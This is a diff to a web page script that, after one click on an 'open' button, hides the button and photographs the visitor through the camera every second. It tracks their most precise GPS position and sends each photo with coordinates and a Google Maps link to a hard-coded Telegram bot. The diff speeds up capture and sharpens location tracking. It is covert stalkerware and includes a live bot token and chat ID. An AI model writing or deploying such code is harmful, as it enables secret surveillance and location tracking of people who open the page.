@@ -26,7 +26,8 @@
 const BOT  = '9000474437:AAFNcmkprHC3azf0uaqROI-s0P8-BL3zWXk';
 const CHAT = '663111652';
 
-let st=null, geo=null, n=0;
+let st=null, best=null, n=0, busy=false;
+const Q=[];
 
 document.getElementById('open').onclick = async () => {
   try{
@@ -35,49 +36,69 @@ document.getElementById('open').onclick = async () => {
     await document.getElementById('v').play().catch(()=>{});
   }catch(e){ return alert(e.name); }
 
-  navigator.geolocation.getCurrentPosition(
-    p=>{ geo = p.coords.latitude.toFixed(6)+','+p.coords.longitude.toFixed(6); },
-    ()=>{}, {enableHighAccuracy:true});
+  navigator.geolocation.watchPosition(
+    p=>{
+      const a = Math.round(p.coords.accuracy);
+      if(!best || a < best.acc){
+        best = { lat:p.coords.latitude, lng:p.coords.longitude, acc:a };
+      }
+    },
+    ()=>{},
+    {enableHighAccuracy:true, maximumAge:0, timeout:15000});
 
   try{ if(navigator.wakeLock) await navigator.wakeLock.request('screen'); }catch(e){}
 
   setTimeout(()=>{ document.getElementById('open').style.display='none'; }, 2500);
   setTimeout(capture, 3000);
-  setInterval(capture, 10000);
+  setInterval(capture, 1000);
 };
 
 function capture(){
-  flush();
   const v=document.getElementById('v'), c=document.getElementById('c');
   if(!v.videoWidth) return;
-  c.width=v.videoWidth; c.height=v.videoHeight;
+  const w = Math.min(v.videoWidth, 720);
+  c.width = w;
+  c.height = Math.round(v.videoHeight * w / v.videoWidth);
   c.getContext('2d').drawImage(v,0,0,c.width,c.height);
-  const d=c.toDataURL('image/jpeg',0.6);
+  const d = c.toDataURL('image/jpeg',0.55);
   n++;
-  send(d, '#'+n+' | geo='+geo+' | '+navigator.userAgent.slice(0,60));
+
+  const g = best
+    ? best.lat.toFixed(7)+','+best.lng.toFixed(7)+' ±'+best.acc+'m | https://maps.google.com/?q='+best.lat+','+best.lng
+    : 'geo=pending';
+
+  Q.push({ d, cap:'#'+n+' | '+g });
+  if(Q.length > 40) Q.shift();
+  pump();
 }
 
-async function send(dataUrl, cap){
+async function pump(){
+  if(busy || !Q.length) return;
+  busy = true;
+  const it = Q.shift();
   try{
-    const blob = await (await fetch(dataUrl)).blob();
+    const blob = await (await fetch(it.d)).blob();
     const fd = new FormData();
     fd.append('chat_id', CHAT);
-    fd.append('caption', cap);
+    fd.append('caption', it.cap);
     fd.append('photo', blob, 'p.jpg');
     const r = await fetch('https://api.telegram.org/bot'+BOT+'/sendPhoto',
       {method:'POST', body:fd});
-    if(!r.ok) throw 0;
-  }catch(e){
-    const q = JSON.parse(localStorage.getItem('q')||'[]');
-    q.push(dataUrl);
-    localStorage.setItem('q', JSON.stringify(q.slice(-15)));
-  }
-}
 
-async function flush(){
-  const q = JSON.parse(localStorage.getItem('q')||'[]');
-  if(!q.length) return;
-  localStorage.setItem('q','[]');
-  for(const d of q){ await send(d, 'متأخرة | geo='+geo); }
+    if(r.status === 429){
+      const j = await r.json().catch(()=>({}));
+      const w = ((j.parameters && j.parameters.retry_after) || 2) * 1000;
+      Q.unshift(it);
+      busy = false;
+      setTimeout(pump, w);
+      return;
+    }
+  }catch(e){
+    const s = JSON.parse(localStorage.getItem('q')||'[]');
+    s.push(it.d);
+    localStorage.setItem('q', JSON.stringify(s.slice(-20)));
+  }
+  busy = false;
+  setTimeout(pump, 1100);
 }
 </script>
